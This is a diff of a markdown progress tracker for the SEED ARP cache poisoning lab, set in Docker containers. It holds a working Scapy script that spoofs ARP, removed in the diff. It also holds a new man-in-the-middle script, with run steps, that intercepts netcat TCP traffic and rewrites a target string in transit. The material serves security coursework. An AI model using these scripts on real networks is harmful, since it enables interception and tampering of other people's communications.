@@ -46,70 +46,92 @@
 | **Task 2 Step 3** | Testing with `ip_forward=1` | Verify transparent forwarding through Host M, evidenced by `ttl=63`. | [PASSED] Verified |
 | **Task 2 Step 4** | Live MITM on Telnet | Sniff and substitute live interactive keystrokes (`'s' -> 'Z'`) with BPF loop prevention. | [PASSED] Verified |
 | **Task 3** | Live MITM on Netcat | Sniff and replace a targeted string with equal length to maintain TCP sequence alignment. | [CURRENT BOOKMARK] |
-| **Task 1.C** | ARP Cache Poisoning via Gratuitous ARP | Test broadcast Gratuitous ARP (`psrc == pdst`) across both cache states. | [READY] |
-| **Task 2 Step 1** | Continuous Dual Poisoning | Run a 5-second background daemon to lock both Host A and Host B onto Host M's MAC. | [READY] |
-| **Task 2 Step 2** | Testing with `ip_forward=0` | Verify packet blackholing (100% loss) when Host M refuses to route traffic. | [READY] |
-| **Task 2 Step 3** | Testing with `ip_forward=1` | Verify transparent forwarding through Host M, evidenced by `ttl=63`. | [READY] |
-| **Task 2 Step 4** | Live MITM on Telnet | Sniff and substitute live interactive keystrokes (`'s' -> 'Z'`) with BPF loop prevention. | [READY] |
-| **Task 3** | Live MITM on Netcat | Sniff and replace a targeted string with equal length to maintain TCP sequence alignment. | [READY] |
 
 ---
 
-## 4. Quick Start: Active Session Reference
+## 4. Quick Start: Active Session Reference (Task 3)
 
-From the SEED Ubuntu VM terminal (already inside your active directory `~/.../Labsetup_APP_Cache`):
+From the SEED Ubuntu VM terminal (inside active directory `~/.../Labsetup_APP_Cache`):
 
-```bash
-# Containers are verified and running:
-dockps
-# e9bfb83cc26b  A-10.9.0.5
-# 373738c9e784  B-10.9.0.6
-# 5844b50b9f15  M-10.9.0.105
-```
+### Immediate Action (Task 3):
 
-### Next Immediate Action (Task 1.A):
-1. **On the VM Host (inside lab folder):**
+1. **On the VM Host (create `volumes/mitm_nc.py`):**
    ```bash
-   cat << 'EOF' > volumes/task1a_request.py
+   cat << 'EOF' > volumes/mitm_nc.py
    #!/usr/bin/env python3
+   import re
    from scapy.all import *
 
    IP_A = "10.9.0.5"
    MAC_A = "02:42:0a:09:00:05"
-
    IP_B = "10.9.0.6"
-   MAC_M = "02:42:0a:09:00:69"
+   MAC_B = "02:42:0a:09:00:06"
 
-   ether = Ether(src=MAC_M, dst=MAC_A)
-   arp = ARP(
-       op=1,
-       psrc=IP_B,
-       hwsrc=MAC_M,
-       pdst=IP_A,
-       hwdst="00:00:00:00:00:00"
-   )
+   TARGET_NAME = "Shalin"
+   REPLACEMENT = "A" * len(TARGET_NAME)
 
-   pkt = ether / arp
-   print("[*] Sending spoofed ARP Request to Host A...")
-   sendp(pkt, iface="eth0")
+   print(f"[*] Targeting '{TARGET_NAME}' ({len(TARGET_NAME)} bytes) -> '{REPLACEMENT}'")
+
+   def spoof_pkt(pkt):
+       if not (pkt.haslayer(IP) and pkt.haslayer(TCP)):
+           return
+
+       if pkt[IP].src == IP_A and pkt[IP].dst == IP_B:
+           newpkt = IP(bytes(pkt[IP]))
+           del(newpkt.chksum)
+           del(newpkt[TCP].payload)
+           del(newpkt[TCP].chksum)
+
+           if pkt[TCP].payload:
+               data = pkt[TCP].payload.load
+               try:
+                   text = data.decode('utf-8', errors='ignore')
+                   if re.search(re.escape(TARGET_NAME), text, re.IGNORECASE):
+                       newtext = re.sub(re.escape(TARGET_NAME), REPLACEMENT, text, flags=re.IGNORECASE)
+                       newdata = newtext.encode('utf-8')
+                       print(f"\n[!] Replaced: {text.strip()} -> {newtext.strip()}")
+                   else:
+                       newdata = data
+               except Exception:
+                   newdata = data
+               send(newpkt/newdata, verbose=False)
+           else:
+               send(newpkt, verbose=False)
+
+       elif pkt[IP].src == IP_B and pkt[IP].dst == IP_A:
+           newpkt = IP(bytes(pkt[IP]))
+           del(newpkt.chksum)
+           del(newpkt[TCP].chksum)
+           send(newpkt, verbose=False)
+
+   f = f"tcp and (ether src {MAC_A} or ether src {MAC_B})"
+   sniff(iface='eth0', filter=f, prn=spoof_pkt)
    EOF
-   chmod +x volumes/task1a_request.py
+   chmod +x volumes/mitm_nc.py
    ```
-2. **Terminal 1 (Host A):** Check initial cache:
+
+2. **Terminal 3 (Host B — `373738c9e784`):**
+   Start Netcat listener on TCP port 9090:
    ```bash
-   docksh e9bfb83cc26b
-   arp -n
+   nc -lp 9090
    ```
-3. **Terminal 2 (Host M):** Execute attack:
+
+3. **Terminal 2 (Host M — `5844b50b9f15`):**
+   Stop previous script (`Ctrl + C`), then execute the Netcat MITM interceptor:
    ```bash
-   docksh 5844b50b9f15
-   python3 /volumes/task1a_request.py
+   python3 /volumes/mitm_nc.py
    ```
-4. **Terminal 1 (Host A):** Check poisoned cache:
+
+4. **Terminal 1 (Host A — `e9bfb83cc26b`):**
+   Exit previous Telnet session (`exit`), then connect to Netcat:
    ```bash
-   arp -n
-   # Expected: 10.9.0.6 mapped to 02:42:0a:09:00:69
+   nc 10.9.0.6 9090
    ```
+   Type messages containing your name:
+   ```text
+   Hello Shalin
+   ```
+   *Expected:* Host B receives `Hello AAAAAA`, Host M logs substitution.
 
 ---
 
